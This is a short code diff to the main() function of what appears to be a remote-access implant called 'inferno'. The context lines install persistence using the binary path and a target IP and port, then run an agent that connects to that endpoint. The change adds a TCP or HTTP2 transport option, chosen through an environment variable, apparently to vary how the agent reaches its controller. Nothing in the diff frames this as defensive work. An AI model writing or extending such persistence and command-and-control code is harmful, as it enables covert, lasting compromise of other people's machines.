@@ -164,9 +164,17 @@ int main(int argc, char* argv[]) {
     if (argc > 0 && argv[0]) {
         inferno::Agent::installPersistence(argv[0], ip, port);
     }
-    
+
+    inferno::TransportType transport_type = inferno::TransportType::TCP;
+    {
+        const char* env_transport = std::getenv("INFERNO_TRANSPORT");
+        if (env_transport && std::strcmp(env_transport, "HTTP2") == 0) {
+            transport_type = inferno::TransportType::HTTP2;
+        }
+    }
+
     std::string binary_path = (argc > 0 && argv[0]) ? argv[0] : "";
-    inferno::Agent agent(ip, port, binary_path);
+    inferno::Agent agent(ip, port, binary_path, transport_type);
     agent.run();
 
     return 0;
